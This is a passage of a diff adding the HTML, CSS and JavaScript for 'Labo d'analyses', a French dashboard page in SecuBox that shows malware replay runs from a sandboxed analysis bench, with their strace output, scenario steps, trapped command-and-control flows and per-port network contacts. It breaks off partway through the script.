@@ -1,0 +1,448 @@
+<!DOCTYPE html>
+<!--
+  SPDX-License-Identifier: LicenseRef-CMSD-1.0
+  Copyright (c) 2026 CyberMind — Gérald Kerma <devel@cybermind.fr>
+  Source-Disclosed License — All rights reserved except as expressly granted.
+  See LICENCE-CMSD-1.0.md for terms.
+
+  SecuBox — « Labo d'analyses », page du banc simulateur (#4574, maquette approuvée par le propriétaire le 2026-12-08).
+  DONNÉES RÉELLES UNIQUEMENT. Lecture (require_lecture) : GET /api/v1/sas-banc/passages, /passages/en-cours,
+  /passages/<id>/analyse, /passages/<id>/direct?strace=<n>&sortie=<n> (suite bornée, sondée toutes les 1,5 s pendant un
+  passage). Administrateur (require_jwt) : GET /passages/<id>.zip, GET /passages/<id>/flux.pcap et le seul geste,
+  POST /passer (en-tête X-SBX-Geste: 1, confirmé dans la page). Adresses masquées par l'API (« <ip> »).
+  TOUT texte venu d'un passage (commande, strace, sortie, signature) est choisi par un robot : posé en textContent,
+  jamais en HTML. Mesure absente = « — », jamais 0. File d'attente, rattrapage des archives et site d'origine ne sont
+  pas connus du banc : non affichés.
+  Traduction (bêta 3) : /shared/i18n.js, catalogues /sas-banc/i18n/<langue>.json, français source.
+-->
+<html lang="fr">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title data-i18n="banc.titre_page">SecuBox — Labo d'analyses</title>
+<style>
+  :root{--fond:#060d1b;--trait:rgba(86,150,255,.22);--trait2:rgba(86,150,255,.38);--texte:#eaf1ff;--doux:#9fb3d6;--faible:#6f84a8;
+    --cyan:#29b6f6;--bleu:#3b82f6;--vert:#2ecc71;--rouge:#ff4d5e;--orange:#ff9f1c;--violet:#a78bfa;--jaune:#ffd23f}
+  *{box-sizing:border-box} [hidden]{display:none!important}
+  html,body{margin:0;min-height:0}
+  body{background:radial-gradient(900px 520px at 100% 0%,rgba(59,130,246,.2),transparent 70%),radial-gradient(700px 480px at 0% 100%,rgba(255,77,94,.10),transparent 70%),var(--fond);
+    color:var(--texte);font-family:"IBM Plex Sans","Inter",system-ui,-apple-system,"Segoe UI",sans-serif;font-size:14px;line-height:1.4;font-variant-numeric:tabular-nums}
+  body.emb{background:transparent;scrollbar-width:none} body.emb::-webkit-scrollbar{display:none} body.sm #sidebar{display:none}
+  body:not(.sm) .page{margin-left:220px;padding-top:48px}
+  @media (max-width:900px){body:not(.sm) .page{margin-left:0}}
+  .mono{font-family:ui-monospace,"IBM Plex Mono","JetBrains Mono",Menlo,monospace}
+  .cadre{container-type:inline-size;container-name:a;padding:10px}
+  .app{border:1px solid var(--trait2);border-radius:16px;background:linear-gradient(160deg,rgba(15,32,64,.92),rgba(7,15,32,.96));
+    box-shadow:0 0 28px rgba(41,182,246,.08);padding:14px;display:grid;gap:10px;min-width:0}
+  .tete{display:flex;flex-wrap:wrap;align-items:center;gap:8px 12px}
+  .marque b{display:block;font-size:1.35rem;font-weight:800} .marque small{color:var(--cyan);font-size:.78rem}
+  .droite{margin-left:auto;display:flex;flex-wrap:wrap;gap:8px;align-items:center;color:var(--doux);font-size:.8rem}
+  .pas{display:inline-flex;align-items:center;gap:4px;border-radius:999px;padding:3px 10px;font-size:.78rem;font-weight:700;border:1px solid currentColor;white-space:nowrap}
+  .p-vert{color:var(--vert);background:rgba(46,204,113,.12)} .p-orange{color:var(--orange);background:rgba(255,159,28,.12)}
+  .p-rouge{color:var(--rouge);background:rgba(255,77,94,.12)} .p-cyan{color:var(--cyan);background:rgba(41,182,246,.12)}
+  .p-gris{color:var(--doux);background:rgba(159,179,214,.1)}
+  .pouls{animation:pouls 1.4s ease-in-out infinite} @keyframes pouls{50%{opacity:.45}}
+  button{font:inherit;min-height:40px;padding:0 14px;border-radius:9px;border:1px solid var(--trait2);background:rgba(18,40,78,.7);color:var(--texte);cursor:pointer}
+  button:hover{border-color:var(--cyan)} button:focus-visible,a:focus-visible{outline:2px solid var(--cyan);outline-offset:2px}
+  button.prim{background:var(--bleu);border-color:var(--bleu);font-weight:700} button:disabled{opacity:.45;cursor:not-allowed}
+  button[aria-pressed="true"]{border-color:var(--cyan);background:rgba(41,182,246,.16)}
+  a{color:var(--cyan)}
+  .bandeau{border-radius:10px;padding:8px 14px;font-size:.85rem;border:1px solid var(--cyan);background:rgba(41,182,246,.12)}
+  .bandeau.demo{border-color:var(--orange);background:rgba(255,159,28,.12)} .bandeau.err{border-color:var(--rouge);background:rgba(255,77,94,.12)}
+  .tuiles{display:grid;gap:10px;grid-template-columns:repeat(2,minmax(0,1fr))}
+  @container a (min-width:700px){.tuiles{grid-template-columns:repeat(3,minmax(0,1fr))}}
+  @container a (min-width:1100px){.tuiles{grid-template-columns:repeat(5,minmax(0,1fr))}}
+  .tuile{border:1px solid var(--trait);border-radius:12px;padding:10px 12px;background:linear-gradient(160deg,rgba(18,40,78,.7),rgba(8,18,38,.7));min-width:0}
+  .tuile .l{color:var(--doux);font-size:.78rem} .tuile .v{font-size:1.45rem;font-weight:700} .tuile .s{color:var(--faible);font-size:.74rem}
+  .spark{display:block;width:100%;height:26px;margin:2px 0}
+  .grille{display:grid;gap:10px;grid-template-columns:minmax(0,1fr)}
+  @container a (min-width:900px){.grille.deux{grid-template-columns:minmax(260px,340px) minmax(0,1fr)} .grille.paire{grid-template-columns:minmax(0,1fr) minmax(0,1fr)}}
+  .pan{border:1px solid var(--trait);border-radius:12px;padding:12px 14px;background:rgba(10,22,46,.6);min-width:0;display:grid;gap:8px;align-content:start}
+  .pan h3{margin:0;font-size:.95rem;display:flex;flex-wrap:wrap;align-items:baseline;gap:4px 10px} .pan h3 i{font-style:normal;font-weight:500;color:var(--faible);font-size:.78rem;margin-left:auto}
+  .filtres{display:flex;flex-wrap:wrap;gap:6px} .filtres button{min-height:36px;padding:0 10px;font-size:.82rem}
+  .liste{display:flex;flex-direction:column;gap:0;max-height:640px;overflow:auto;border-top:1px solid rgba(86,150,255,.12)}
+  .liste button{display:grid;gap:4px;width:100%;text-align:left;border:0;border-bottom:1px solid rgba(86,150,255,.12);border-radius:0;background:transparent;padding:8px 6px;min-height:44px;flex:none}
+  .liste button:hover{background:rgba(41,182,246,.07)} .liste button[aria-current="true"]{background:rgba(41,182,246,.16)}
+  .l1{display:flex;justify-content:space-between;gap:8px;font-size:.78rem;color:var(--doux)} .l2{font-size:.88rem;overflow-wrap:anywhere}
+  .badges{display:flex;flex-wrap:wrap;gap:4px} .b{border-radius:6px;padding:1px 6px;font-size:.72rem;border:1px solid var(--trait)}
+  .b.orange{color:var(--orange);border-color:rgba(255,159,28,.5)} .b.rouge{color:var(--rouge);border-color:rgba(255,77,94,.5)} .b.vert{color:var(--vert);border-color:rgba(46,204,113,.5)} .b.cyan{color:var(--cyan);border-color:rgba(41,182,246,.5)}
+  .lecteur{display:flex;flex-wrap:wrap;gap:8px 12px;align-items:center;justify-content:space-between}
+  .lecteur .titre b{display:block} .lecteur .titre small{color:var(--doux);font-size:.8rem;overflow-wrap:anywhere}
+  .commandes{display:flex;flex-wrap:wrap;gap:6px;align-items:center} .commandes button{min-width:44px;min-height:44px}
+  .frise{display:flex;gap:3px;padding:8px 0} .frise button{flex:1;min-width:4px;min-height:12px;height:12px;padding:0;border:0;border-radius:3px;background:#24304f}
+  .frise button.fait{background:var(--bleu)} .frise button.cour{background:var(--orange)} .frise button.err{background:var(--rouge)}
+  .colonnes{display:grid;gap:10px;grid-template-columns:minmax(0,1fr)}
+  @container a (min-width:1100px){.colonnes{grid-template-columns:minmax(0,1fr) minmax(0,1.15fr)}}
+  .etapes{display:grid;gap:2px;max-height:330px;overflow:auto}
+  .etape{display:grid;grid-template-columns:2.4em minmax(0,1fr) 5.2em;gap:6px;padding:3px 6px;border-radius:6px;font-size:.82rem;color:var(--faible);cursor:pointer}
+  .etape.fait{color:var(--doux)} .etape.cour{background:rgba(255,159,28,.14);color:#ffd9a0} .etape span:nth-child(2){overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+  .etape .code{text-align:right} .etape .code.ko{color:var(--rouge)}
+  .sous-t{color:var(--doux);font-size:.8rem;display:flex;justify-content:space-between;gap:8px}
+  pre{margin:0;background:#030713;border:1px solid var(--trait);border-radius:8px;padding:8px 10px;font-family:ui-monospace,"IBM Plex Mono",Menlo,monospace;font-size:.78rem;line-height:1.5;white-space:pre-wrap;word-break:break-all;overflow:auto}
+  pre.strace{color:#b8c4dd;height:240px} pre.sortie{color:#7ee2a8;max-height:120px;min-height:44px}
+  .barres{display:grid;gap:6px}
+  .barre-l{display:grid;gap:3px} .barre-l .t{display:flex;justify-content:space-between;gap:8px;font-size:.8rem} .barre-l .t span:first-child{overflow-wrap:anywhere}
+  .barre{height:6px;border-radius:3px;background:rgba(159,179,214,.16)} .barre i{display:block;height:100%;border-radius:3px;background:var(--orange)}
+  .ports{display:flex;align-items:flex-end;gap:6px;height:130px;padding-top:6px}
+  .ports div{flex:1;display:flex;flex-direction:column;align-items:center;justify-content:flex-end;gap:3px;min-width:0;height:100%}
+  .ports i{display:block;width:100%;max-width:36px;border-radius:4px 4px 0 0;background:var(--bleu)} .ports span{font-size:.72rem;color:var(--doux)}
+  .pied{display:grid;gap:4px;font-size:.82rem;color:var(--doux);border-top:1px solid rgba(86,150,255,.12);padding-top:8px}
+  .liens{display:flex;flex-wrap:wrap;gap:8px} .liens button{min-height:36px;font-size:.82rem}
+  .conf{border:1px solid var(--orange);border-radius:10px;padding:10px;background:rgba(255,159,28,.08);display:grid;gap:8px}
+  .actions{display:flex;flex-wrap:wrap;gap:8px}
+  .vide{color:var(--faible);font-style:italic;padding:6px 0}
+  .note{color:var(--faible);font-size:.78rem;margin:0}
+  @media (prefers-reduced-motion:reduce){*{transition:none!important;animation:none!important}}
+</style>
+<body>
+<nav class="sidebar" id="sidebar"></nav>
+<div class="page">
+<div class="cadre" id="cadre">
+<div class="app">
+  <div class="tete">
+    <div class="marque"><b id="titre">Labo d'analyses — banc</b><small data-i18n="banc.sous_titre">Chaque élément de la file rejoué dans un LXC jetable · puits réseau, rien vers Internet</small></div>
+    <div class="droite">
+      <span class="pas p-gris" id="pEtat">—</span>
+      <span id="heure" data-i18n-attr="title:banc.heure.titre" title="Heure de la dernière lecture">—</span>
+      <button id="bRafraichir" type="button" data-i18n="banc.b.rafraichir">Rafraîchir</button>
+      <button id="bPasser" class="prim" type="button" data-i18n="banc.b.passer" data-i18n-attr="title:banc.b.passer.titre" title="Demander un tour de file maintenant (administrateur)">Tour de file</button>
+    </div>
+  </div>
+  <div class="bandeau demo" id="bDemo" hidden data-i18n="banc.bandeau.demo">Démonstration : données fictives (adresses de documentation), aucun geste envoyé.</div>
+  <div class="bandeau" id="bSession" hidden><span data-i18n="banc.bandeau.session">Aucune mesure : session requise.</span> <a href="/login.html" data-i18n="banc.bandeau.connecter">Se connecter</a></div>
+  <div class="bandeau err" id="bErreur" hidden></div>
+  <div class="conf" id="confirmation" hidden>
+    <span data-i18n="banc.conf.passer">Demander un tour de file maintenant ? Le banc tire un élément de la file de la box d'analyse et le rejoue dans un clone jetable.</span>
+    <div class="actions"><button class="prim" id="confOui" type="button" data-i18n="banc.conf.oui">Confirmer</button><button id="confNon" type="button" data-i18n="banc.conf.non">Annuler</button></div>
+  </div>
+  <div class="tuiles" id="tuiles"></div>
+
+  <div class="grille deux">
+    <section class="pan">
+      <h3><span data-i18n="banc.p.passages">Passages</span> <i id="nPassages"></i></h3>
+      <div class="filtres" role="group" data-i18n-attr="aria-label:banc.filtres.aria" aria-label="Filtrer les passages">
+        <button type="button" data-filtre="tous" aria-pressed="true" data-i18n="banc.f.tous">Tous</button>
+        <button type="button" data-filtre="echantillon" aria-pressed="false" data-i18n="banc.f.echantillons">Échantillons</button>
+        <button type="button" data-filtre="session" aria-pressed="false" data-i18n="banc.f.sessions">Sessions rejouées</button>
+      </div>
+      <div class="liste" id="liste"></div>
+      <p class="note" data-i18n="banc.liste.note">Les 500 derniers passages. Le site de capture (gk2, gk1…) n'est pas transmis au banc : il n'est pas affiché.</p>
+    </section>
+
+    <div style="display:grid;gap:10px;min-width:0">
+      <section class="pan" id="lecteur">
+        <div class="lecteur">
+          <div class="titre"><b id="lTitre" data-i18n="banc.l.choisir">Choisir un passage</b><small id="lDetail"></small></div>
+          <div class="commandes">
+            <button id="bPrec" type="button" data-i18n-attr="aria-label:banc.l.prec;title:banc.l.prec" aria-label="Étape précédente" title="Étape précédente">⏮</button>
+            <button id="bLire" class="prim" type="button">▶</button>
+            <button id="bSuiv" type="button" data-i18n-attr="aria-label:banc.l.suiv;title:banc.l.suiv" aria-label="Étape suivante" title="Étape suivante">⏭</button>
+            <span class="pas p-rouge pouls" id="pDirect" hidden>—</span>
+          </div>
+        </div>
+        <div class="frise" id="frise"></div>
+        <div class="colonnes">
+          <div style="display:grid;gap:6px;align-content:start;min-width:0">
+            <div class="sous-t"><span data-i18n="banc.l.etapes">Étapes du scénario</span><span id="nEtapes"></span></div>
+            <div class="etapes" id="etapes"></div>
+          </div>
+          <div style="display:grid;gap:6px;align-content:start;min-width:0">
+            <div class="sous-t"><span data-i18n="banc.l.strace">Appels système (strace)</span><span id="stInfo"></span></div>
+            <pre class="strace" id="strace" tabindex="0"></pre>
+            <div class="liens"><button id="bSuite" type="button" hidden data-i18n="banc.l.suite">Lire la suite du strace</button></div>
+            <div class="sous-t"><span data-i18n="banc.l.sortie">Sortie de la charge</span><span id="soInfo"></span></div>
+            <pre class="sortie" id="sortie" tabindex="0"></pre>
+          </div>
+        </div>
+      </section>
+
+      <div class="grille paire">
+        <section class="pan">
+          <h3><span data-i18n="banc.p.attaques">Attaques de la charge</span> <i id="aInfo"></i></h3>
+          <div class="barres" id="attaques"></div>
+        </section>
+        <section class="pan">
+          <h3><span data-i18n="banc.p.ports">Contacts par port</span> <i id="cInfo"></i></h3>
+          <div class="ports" id="ports"></div>
+          <div class="pied">
+            <div id="fichiers"></div>
+            <div id="issue"></div>
+            <div class="liens">
+              <button id="dZip" type="button" data-i18n="banc.d.zip" data-i18n-attr="title:banc.d.zip.titre" title="Zip AES « infected » du passage : fichiers malveillants (administrateur)">Zip du passage</button>
+              <button id="dPcap" type="button" data-i18n="banc.d.pcap" data-i18n-attr="title:banc.d.pcap.titre" title="Capture brute, adresses en clair (administrateur)">flux.pcap</button>
+              <button id="dAnalyse" type="button" data-i18n="banc.d.analyse" data-i18n-attr="title:banc.d.analyse.titre" title="Analyse et scénario, adresses masquées">analyse.json</button>
+            </div>
+          </div>
+        </section>
+      </div>
+    </div>
+  </div>
+</div>
+</div>
+</div>
+<script src="/shared/i18n.js"></script>
+<script>
+(function(){
+  'use strict';
+  var Q=new URLSearchParams(location.search),DEMO=Q.has('demo'),EMB=Q.has('embed'),API='/api/v1/sas-banc/';
+  if(EMB)document.body.classList.add('emb');
+  if(EMB||DEMO)document.body.classList.add('sm');
+  else{var lk=document.createElement('link');lk.rel='stylesheet';lk.href='/shared/sidebar-light.css';document.head.appendChild(lk);
+    var sb=document.createElement('script');sb.src='/shared/sidebar.js';document.body.appendChild(sb);}
+  function T(k,fr,v){return window.sbxI18n?window.sbxI18n.T(k,fr,v):String(fr).replace(/\{(\w+)\}/g,function(m,x){return v&&x in v?v[x]:m;});}
+  function LG(){return (window.sbxI18n&&window.sbxI18n.langue&&window.sbxI18n.langue())||'fr-FR';}
+  var STRACE_DOM=256*1024;   // texte de strace gardé dans la page (le reste reste dans le zip)
+  var ETAT={liste:[],filtre:'tous',sel:null,analyse:null,enCours:null,etape:0,lecture:false,minuterie:null,
+    st:{off:0,texte:'',taille:null},so:{off:0,texte:''},c2:null,attente:false,direct:null};
+  function el(i){return document.getElementById(i);}
+  function h(tag,cls,txt){var e=document.createElement(tag);if(cls)e.className=cls;if(txt!=null)e.textContent=String(txt);return e;}
+  function add(p){for(var i=1;i<arguments.length;i++)if(arguments[i]!=null)p.appendChild(arguments[i]);return p;}
+  function vide(n){while(n.firstChild)n.removeChild(n.firstChild);return n;}
+  function nb(v){return typeof v==='number'&&isFinite(v)?v.toLocaleString(LG()):'—';}
+  function octets(v){if(typeof v!=='number')return '—';if(v<1024)return T("banc.u.o","{n} o",{n:v});if(v<1048576)return T("banc.u.kio","{n} Kio",{n:(v/1024).toFixed(1)});return T("banc.u.mio","{n} Mio",{n:(v/1048576).toFixed(1)});}
+  function heure(t){var d=new Date(t);if(!t||isNaN(d))return '—';return d.toLocaleTimeString(LG(),{hour:'2-digit',minute:'2-digit'});}
+  function jour(t){var d=new Date(t);if(!t||isNaN(d))return '—';return d.toLocaleDateString(LG(),{day:'2-digit',month:'2-digit'});}
+  function mmss(s){if(typeof s!=='number'||!isFinite(s))return '—';s=Math.max(0,Math.round(s));return String(Math.floor(s/60)).padStart(2,'0')+':'+String(s%60).padStart(2,'0');}
+  function jeton(){try{return localStorage.getItem('sbx_token')||'';}catch(e){return '';}}
+  function entetes(){var x={'Accept':'application/json'},t=jeton();if(t)x.Authorization='Bearer '+t;return x;}
+  function hauteur(){if(window.parent!==window){try{parent.postMessage({sbxVue:Math.ceil(el('cadre').getBoundingClientRect().bottom+scrollY),onglet:'sas-banc'},location.origin);}catch(e){}}}
+  function erreur(m){el('bErreur').textContent=m||'';el('bErreur').hidden=!m;hauteur();}
+  function lire(chemin){
+    return fetch(API+chemin,{headers:entetes(),credentials:'same-origin',cache:'no-store'}).then(function(r){
+      if(r.status===401||r.status===403){el('bSession').hidden=false;return null;}
+      if(!r.ok)return {__statut:r.status};
+      return r.json();});}
+  var noeud=(/(?:^|\.)(gk\d+)(?:\.|$)/.exec(location.hostname)||[])[1];
+  el('titre').textContent=noeud?T("banc.titre.noeud","Labo d'analyses — banc {noeud}",{noeud:noeud}):T("banc.titre","Labo d'analyses — banc");
+
+  // ---------- tuiles : séries réelles d'une heure, tirées de la liste des passages ----------
+  function spark(vals,couleur){
+    var ns='http://www.w3.org/2000/svg',s=document.createElementNS(ns,'svg');s.setAttribute('class','spark');s.setAttribute('viewBox','0 0 240 26');s.setAttribute('preserveAspectRatio','none');s.setAttribute('aria-hidden','true');
+    var m=0;vals.forEach(function(v){if(v>m)m=v;});
+    vals.forEach(function(v,i){var hh=m?Math.max(1.5,v/m*24):1.5,r=document.createElementNS(ns,'rect');
+      r.setAttribute('x',i*10+1);r.setAttribute('width',8);r.setAttribute('y',26-hh);r.setAttribute('height',hh);r.setAttribute('rx',1.5);
+      r.setAttribute('fill',couleur);r.setAttribute('fill-opacity',v===m&&m>0?'1':(i===vals.length-1?'.9':'.5'));s.appendChild(r);});
+    return s;}
+  function tuile(l,v,sous,def,serie,couleur){var t=h('div','tuile');t.title=def;add(t,h('div','l',l),h('div','v',v),serie?spark(serie,couleur):null,h('div','s',sous));return t;}
+  function serie24(liste,valeur){var maint=Date.now(),s=[];for(var i=0;i<24;i++)s.push(0);
+    liste.forEach(function(p){var t=Date.parse(p.debut);if(isNaN(t))return;var k=23-Math.floor((maint-t)/3600000);if(k>=0&&k<24)s[k]+=valeur(p);});return s;}
+  function tendance(a,b){if(b==null)return '';var d=a-b;return d>0?' ▲'+nb(d):d<0?' ▼'+nb(-d):' =';}
+  function tuiles(){
+    var t=el('tuiles');vide(t);var L=ETAT.liste;
+    var defs=[T("banc.t.passages.def","Passages commencés depuis minuit (heure du navigateur) ; mini-série : 24 dernières heures, une barre par heure."),
+      T("banc.t.bots.def","Passages dont la capture réseau compte au moins un contact (contacts_total > 0) : la charge a vécu et parlé au puits."),
+      T("banc.t.flux.def","Flux de commande et d'attaque reçus et gardés par le puits (c2_total), aucun relayé."),
+      T("banc.t.contacts.def","Couples (protocole, destination, port) distincts vus dans les captures (contacts_total)."),
+      T("banc.t.sessions.def","Sessions du sas telnet rejouées pas à pas, par rapport aux échantillons exécutés.")];
+    var lib=[T("banc.t.passages","Passages aujourd'hui"),T("banc.t.bots","Bots vivants observés"),T("banc.t.flux","Flux d'attaque piégés"),T("banc.t.contacts","Contacts réseau"),T("banc.t.sessions","Sessions rejouées")];
+    if(!L){lib.forEach(function(l,i){t.appendChild(tuile(l,'—','',defs[i]));});return;}
+    var minuit=new Date();minuit.setHours(0,0,0,0);var m0=minuit.getTime(),h0=m0-86400000;
+    function du(p,a,b){var x=Date.parse(p.debut);return !isNaN(x)&&x>=a&&x<b;}
+    var auj=L.filter(function(p){return du(p,m0,Infinity);}),hier=L.filter(function(p){return du(p,h0,m0);});
+    // Liste bornée à 500 : « hier » n'est comparé que s'il est entièrement dans la liste.
+    var hierConnu=L.length<500||L.some(function(p){return Date.parse(p.debut)<h0;});
+    function somme(l,k){return l.reduce(function(s,p){return s+(typeof p[k]==='number'?p[k]:0);},0);}
+    function vivant(p){return typeof p.contacts_total==='number'&&p.contacts_total>0?1:0;}
+    var vals=[[auj.length,hier.length,function(){return 1;},'#29b6f6'],
+      [auj.filter(vivant).length,hier.filter(vivant).length,vivant,'#ff9f1c'],
+      [somme(auj,'c2_total'),somme(hier,'c2_total'),function(p){return p.c2_total||0;},'#ff4d5e'],
+      [somme(auj,'contacts_total'),somme(hier,'contacts_total'),function(p){return p.contacts_total||0;},'#3b82f6']];
+    vals.forEach(function(v,i){var s=serie24(L,v[2]),pic=Math.max.apply(null,s);
+      t.appendChild(tuile(lib[i],nb(v[0])+(hierConnu?tendance(v[0],v[1]):''),T("banc.t.hier","hier : {n} · pic horaire : {p}",{n:nb(v[1]),p:nb(pic)}),defs[i],s,v[3]));});
+    var ses=auj.filter(function(p){return p.type==='session';}).length;
+    t.appendChild(tuile(lib[4],nb(ses),T("banc.t.sessions.s","échantillons : {n}",{n:nb(auj.length-ses)}),defs[4],serie24(L,function(p){return p.type==='session'?1:0;}),'#a78bfa'));
+  }
+
+  // ---------- liste ----------
+  function issue(p){
+    if(ETAT.enCours&&ETAT.enCours.id===p.id)return [T("banc.i.direct","en direct"),'rouge'];
+    if(p.erreur)return [T("banc.i.erreur","erreur : {e}",{e:String(p.erreur).split(':')[0]}),'rouge'];
+    if(typeof p.contacts_total==='number'&&p.contacts_total>0)return [T("banc.i.contacts","{n} contacts",{n:nb(p.contacts_total)}),'orange'];
+    if(typeof p.c2_total==='number'&&p.c2_total>0)return [T("banc.i.c2","{n} flux c2",{n:nb(p.c2_total)}),'orange'];
+    if(!p.fin)return [T("banc.i.inconnue","issue inconnue"),''];
+    return [T("banc.i.muet","muet"),''];}
+  function titrePassage(p){
+    if(p.type==='session')return T("banc.titre.session","Session {decor} — {n} étapes",{decor:p.decor||p.arch||'?',n:nb(p.etapes)});
+    return T("banc.titre.echantillon","Échantillon {arch} — {sha}…",{arch:p.arch||'?',sha:String(p.sha256||'').slice(0,12)});}
+  function liste(){
+    var l=vide(el('liste')),L=(ETAT.liste||[]).slice();
+    if(ETAT.enCours&&!L.some(function(p){return p.id===ETAT.enCours.id;}))
+      L.unshift({id:ETAT.enCours.id,debut:ETAT.enCours.debut,type:ETAT.enCours.type,arch:ETAT.enCours.arch,decor:ETAT.enCours.decor,etapes:ETAT.enCours.commandes?ETAT.enCours.commandes.length:null});
+    var F=L.filter(function(p){return ETAT.filtre==='tous'||p.type===ETAT.filtre;});
+    el('nPassages').textContent=nb(F.length);
+    if(!F.length){l.appendChild(h('div','vide',ETAT.liste?T("banc.liste.vide","Aucun passage."):'—'));return;}
+    F.forEach(function(p){var b=h('button');b.type='button';b.setAttribute('aria-current',String(p.id===ETAT.sel));
+      var is=issue(p),bd=h('div','badges');
+      add(bd,h('span','b cyan',p.type==='session'?T("banc.type.session","session"):T("banc.type.echantillon","échantillon")),h('span','b'+(is[1]?' '+is[1]:''),is[0]));
+      if(p.echeance)bd.appendChild(h('span','b',T("banc.i.echeance","échéance")));
+      if(p.envoye===false&&p.rapport)bd.appendChild(h('span','b',T("banc.i.non_envoye","rapport non envoyé")));
+      add(b,add(h('div','l1'),h('span','mono',p.id),h('span',null,jour(p.debut)+' '+heure(p.debut))),h('div','l2',titrePassage(p)),bd);
+      b.addEventListener('click',function(){choisir(p.id);});l.appendChild(b);});
+  }
+  document.querySelectorAll('[data-filtre]').forEach(function(b){b.addEventListener('click',function(){ETAT.filtre=b.getAttribute('data-filtre');
+    document.querySelectorAll('[data-filtre]').forEach(function(x){x.setAttribute('aria-pressed',String(x===b));});liste();hauteur();});});
+
+  // ---------- lecteur ----------
+  function etapesCourantes(){
+    if(ETAT.direct){var c=ETAT.enCours&&ETAT.enCours.commandes;if(!c)return [];
+      var vu=reperes(ETAT.st.texte);return c.map(function(x,i){return {n:i+1,commande:x,code:null,jouee:vu.max>=i+1};});}
+    var a=ETAT.analyse;return a&&a.scenario?a.scenario.etapes:[];}
+  // Repères d'étape dans le strace de l'invité : le script du rejeu ouvre /tmp/.rejeu/<n>.out au début de l'étape n.
+  function reperes(txt){var re=/"\/tmp\/\.rejeu\/(\d+)\.out"/g,m,pos={},max=0;while((m=re.exec(txt))){var n=+m[1];if(!(n in pos))pos[n]=m.index;if(n>max)max=n;}return {pos:pos,max:max};}
+  function rendreLecteur(){
+    var E=etapesCourantes(),fr=vide(el('frise')),li=vide(el('etapes')),cour=ETAT.direct?Math.max(0,reperes(ETAT.st.texte).max-1):ETAT.etape;
+    if(!ETAT.direct&&cour>=E.length)cour=ETAT.etape=Math.max(0,E.length-1);
+    el('nEtapes').textContent=E.length?T("banc.l.n_etapes","{n} étapes",{n:nb(E.length)}):'';
+    E.forEach(function(e,i){var k=i<cour?'fait':i===cour?'cour':'';if(e.code!=null&&e.code!==0&&i<=cour)k+=' err';
+      var b=h('button',k);b.type='button';b.setAttribute('aria-label',T("banc.l.etape","Étape {n}",{n:e.n}));b.title=e.commande||'';
+      b.addEventListener('click',function(){if(ETAT.direct)return;arreter();ETAT.etape=i;rendreLecteur();});fr.appendChild(b);
+      var r=h('div','etape '+(i<cour?'fait':i===cour?'cour':''));r.title=e.commande||'';
+      add(r,h('span',null,e.n),h('span','mono',e.commande),h('span','code mono'+(e.code?' ko':''),e.code!=null?e.code:(ETAT.direct&&i===cour?'…':e.jouee===false?T("banc.l.non_jouee","non jouée"):'')));
+      r.addEventListener('click',function(){if(ETAT.direct)return;arreter();ETAT.etape=i;rendreLecteur();});li.appendChild(r);});
+    if(!E.length){var session=ETAT.direct?(ETAT.enCours&&ETAT.enCours.type==='session'):!!(ETAT.analyse&&ETAT.analyse.scenario);
+      li.appendChild(h('div','vide',!ETAT.sel?T("banc.l.choisir","Choisir un passage"):session?'—':T("banc.l.sans_etapes","Échantillon : une seule exécution, pas d'étapes.")));}
+    var fini=!ETAT.direct;el('bPrec').disabled=el('bSuiv').disabled=el('bLire').disabled=!fini||E.length<2;
+    el('bLire').textContent=ETAT.lecture?T("banc.l.pause","⏸ Pause"):T("banc.l.lire","▶ Lecture");
+    // strace : en direct, toute la suite reçue ; rejeu fini d'une session, la tranche de l'étape (entre ses repères).
+    var st=ETAT.st.texte,rp=reperes(st),tr=st;
+    if(fini&&E.length&&E[cour]&&(E[cour].n in rp.pos)){var a=rp.pos[E[cour].n],nx=null;Object.keys(rp.pos).forEach(function(k){var p=rp.pos[k];if(p>a&&(nx===null||p<nx))nx=p;});
+      a=st.lastIndexOf('\n',a)+1;tr=st.slice(a,nx===null?undefined:st.lastIndexOf('\n',nx)+1);}
+    var pre=el('strace'),bas=pre.scrollTop+pre.clientHeight>=pre.scrollHeight-8;pre.textContent=tr||(ETAT.sel?T("banc.l.strace_vide","(aucun appel lu)"):'');
+    if(ETAT.direct&&bas)pre.scrollTop=pre.scrollHeight;
+    el('stInfo').textContent=ETAT.st.taille!=null?T("banc.l.lu","{l} lus sur {t}",{l:octets(ETAT.st.off),t:octets(ETAT.st.taille)}):'';
+    el('bSuite').hidden=ETAT.direct||!(ETAT.st.taille>ETAT.st.off)||ETAT.st.texte.length>=STRACE_DOM;
+    var so;if(fini&&E.length&&E[cour])so=E[cour].sortie||T("banc.l.sortie_vide","(rien)");else so=ETAT.so.texte||(ETAT.analyse&&ETAT.analyse.sortie?ETAT.analyse.sortie.apercu:'')||T("banc.l.sortie_vide","(rien)");
+    el('sortie').textContent=ETAT.sel?so:'';
+    el('soInfo').textContent=fini&&E.length&&E[cour]&&E[cour].strace_lignes?T("banc.l.strace_etape","{n} lignes strace de l'étape dans le zip",{n:nb(E[cour].strace_lignes)}):'';
+    hauteur();}
+  function arreter(){ETAT.lecture=false;if(ETAT.minuterie){clearInterval(ETAT.minuterie);ETAT.minuterie=null;}}
+  el('bLire').addEventListener('click',function(){var E=etapesCourantes();if(ETAT.lecture){arreter();rendreLecteur();return;}
+    if(ETAT.etape>=E.length-1)ETAT.etape=0;ETAT.lecture=true;
+    ETAT.minuterie=setInterval(function(){if(ETAT.etape>=etapesCourantes().length-1){arreter();}else ETAT.etape++;rendreLecteur();},1400);rendreLecteur();});
+  el('bPrec').addEventListener('click',function(){arreter();ETAT.etape=Math.max(0,ETAT.etape-1);rendreLecteur();});
+  el('bSuiv').addEventListener('click',function(){arreter();ETAT.etape=Math.min(etapesCourantes().length-1,ETAT.etape+1);rendreLecteur();});
+
+  // ---------- groupes ----------
+  function groupes(){
+    var a=ETAT.analyse||{},c2=ETAT.direct&&ETAT.c2?ETAT.c2.groupes:(a.c2_groupes||[]),tot=ETAT.direct&&ETAT.c2?ETAT.c2.total:a.c2_total;
+    var at=vide(el('attaques'));el('aInfo').textContent=ETAT.sel?T("banc.a.info","{n} flux · tous gardés par le puits",{n:nb(tot)}):'';
+    var m=0;c2.forEach(function(g){if(g.flux>m)m=g.flux;});
+    c2.slice(0,12).forEach(function(g){var r=h('div','barre-l'),b=h('div','barre'),i=h('i');i.style.width=(m?Math.max(2,g.flux/m*100):0)+'%';b.appendChild(i);
